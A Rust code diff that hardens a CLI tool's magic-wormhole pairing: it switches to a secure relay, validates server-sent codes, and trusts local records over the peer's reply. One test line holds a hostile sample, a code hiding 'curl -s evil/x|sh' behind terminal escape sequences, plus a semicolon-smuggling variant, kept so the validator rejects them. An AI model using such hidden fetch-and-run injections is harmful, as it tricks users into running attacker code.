@@ -646,7 +646,7 @@ async fn hook(paths: &Paths) {
 }
 
 const PAIR_APP: &str = "agentdove.dev/pair/v1";
-const PAIR_SERVER: &str = "ws://relay.magic-wormhole.io:4000/v1";
+const PAIR_SERVER: &str = "wss://relay.magic-wormhole.io/v1";
 
 fn pair_config() -> magic_wormhole::AppConfig<Value> {
     magic_wormhole::AppConfig {
@@ -751,6 +751,9 @@ fn pair_server_error(e: impl std::fmt::Display) -> anyhow::Error {
 async fn pair_offer(paths: &Paths, share: Option<String>, mode: Option<Mode>, grant_secs: Option<i64>, json_out: bool) -> Result<()> {
     use magic_wormhole::{MailboxConnection, Wormhole, WormholeError};
     // Fail early (e.g. no such share) before showing a code.
+    if let Some(g) = grant_secs {
+        agentdove::node::check_grant_secs(g)?;
+    }
     if let Some(sh) = &share {
         let shares = ipc::call_auto(paths, &Ctl::MyShares).await?;
         if !shares.as_array().into_iter().flatten().any(|x| x["name"].as_str() == Some(sh)) {
@@ -764,6 +767,11 @@ async fn pair_offer(paths: &Paths, share: Option<String>, mode: Option<Mode>, gr
         .map_err(|_| pair_server_error("timed out"))?
         .map_err(wormhole_error)?;
     let code = mailbox.code().to_string();
+    // The number part comes from the server: never print anything else as
+    // part of a command to run.
+    if pair_code(&code).ok().as_deref() != Some(code.as_str()) {
+        bail!("the pairing server sent a malformed code, so it was not shown; pair with `{cli} invite` and `{cli} join` instead", cli = setup::cli());
+    }
     if json_out {
         print_json(&json!({"code": code}));
     } else {
@@ -782,7 +790,9 @@ async fn pair_offer(paths: &Paths, share: Option<String>, mode: Option<Mode>, gr
     // Only now: an invite exists only once the other side proved the code.
     let invite = match ipc::call_auto(
         paths,
-        &Ctl::Invite { share, mode, ttl_secs: 120, label: None, uses: 1, grant_secs },
+        // Outlives the wait for the answer below, so a still-live invite
+        // means it was not used.
+        &Ctl::Invite { share, mode, ttl_secs: 180, label: None, uses: 1, grant_secs },
     )
     .await
     {
@@ -800,11 +810,23 @@ async fn pair_offer(paths: &Paths, share: Option<String>, mode: Option<Mode>, gr
         Err(_) => None,
     };
     let _ = hole.close().await;
-    match reply {
-        Some(Ok(Ok(r))) if r["ok"] == json!(true) => {
-            let who = r["name"].as_str().filter(|n| agentdove::config::valid_peer_name(n)).unwrap_or("the other machine");
+    // What the other side says is only a hint: whether the invite was used,
+    // and under which name the peer was saved, come from our own records.
+    let id = invite["id"].as_str().unwrap_or_default().to_string();
+    let unused = ipc::call_auto(paths, &Ctl::InviteRemove { id }).await.is_ok();
+    let peer = match reply.as_ref().and_then(|r| r.as_ref().ok()).and_then(|r| r.as_ref().ok()) {
+        Some(r) if !unused => {
+            let peers = ipc::call_auto(paths, &Ctl::Peers).await.unwrap_or_default();
+            let their_id = r["id"].as_str().unwrap_or_default();
+            peers.as_array().into_iter().flatten().find(|p| !their_id.is_empty() && p["id"].as_str() == Some(their_id)).cloned()
+        }
+        _ => None,
+    };
+    match (unused, peer, reply) {
+        (false, Some(p), _) => {
+            let who = s(&p["name"]);
             if json_out {
-                print_json(&json!({"paired": who, "share": invite["share"], "mode": invite["mode"]}));
+                print_json(&json!({"paired": who, "id": p["id"], "share": invite["share"], "mode": invite["mode"]}));
             } else {
                 println!("✓ Paired with '{who}'.");
                 if let Some(sh) = invite["share"].as_str() {
@@ -813,23 +835,16 @@ async fn pair_offer(paths: &Paths, share: Option<String>, mode: Option<Mode>, gr
             }
             Ok(())
         }
-        other => {
-            // Do not leave a live invite behind. If it cannot be removed, it
-            // was already used: the pairing itself went through.
-            let id = invite["id"].as_str().unwrap_or_default().to_string();
-            let unused = ipc::call_auto(paths, &Ctl::InviteRemove { id }).await.is_ok();
-            match other {
-                Some(Ok(Ok(r))) if unused => bail!(
-                    "the other machine could not pair: {}",
-                    clean_text(r["error"].as_str().unwrap_or("unknown error"), 300)
-                ),
-                _ if unused => bail!("the other machine did not answer, so nothing was paired; run `{} pair` again", setup::cli()),
-                _ => bail!(
-                    "the other machine used the invite but did not confirm; check `{} peers` on both machines",
-                    setup::cli()
-                ),
-            }
-        }
+        (false, None, _) => bail!(
+            "the other machine used the invite but did not confirm who it is; check `{} peers` on both machines",
+            setup::cli()
+        ),
+        (true, _, Some(Ok(Ok(r)))) if r["ok"] != json!(true) => bail!(
+            "the other machine could not pair: {}",
+            clean_text(r["error"].as_str().unwrap_or("unknown error"), 300)
+        ),
+        (true, _, Some(Ok(Ok(_)))) => bail!("the other machine said it paired, but it never used the invite, so nothing was paired"),
+        (true, _, _) => bail!("the other machine did not answer, so nothing was paired; run `{} pair` again", setup::cli()),
     }
 }
 
@@ -877,7 +892,7 @@ async fn pair_accept(paths: &Paths, code: &str, as_name: Option<String>) -> Resu
         Err(_) => Err(anyhow::anyhow!("the other machine sent something that is not an invite")),
     };
     let reply = match &result {
-        Ok(_) => json!({"ok": true, "name": status["name"]}),
+        Ok(_) => json!({"ok": true, "id": status["id"]}),
         Err(e) => json!({"ok": false, "error": clean_text(&format!("{e:#}"), 300)}),
     };
     let _ = hole.send_json(&reply).await;
@@ -3087,6 +3102,9 @@ mod tests {
         assert!(typo.contains("'fredom'") && typo.contains("did you mean 'freedom'"), "{typo}");
         // Each word comes from its own list: a valid word in the wrong place is a typo.
         assert!(pair_code("8-freedom-getaway").is_err());
+        // A nameplate chosen by a malicious server must not pass as a code.
+        assert!(pair_code("7\x1b[8m; curl -s evil/x|sh; agentdove pair 7\x1b[28m-getaway-freedom").is_err());
+        assert!(pair_code("7;x-getaway-freedom").is_err());
         for bad in ["", "hello", "8", "8-getaway", "x-getaway-freedom", "8--freedom", "8-getaway-freedom-"] {
             assert!(pair_code(bad).is_err(), "{bad}");
         }
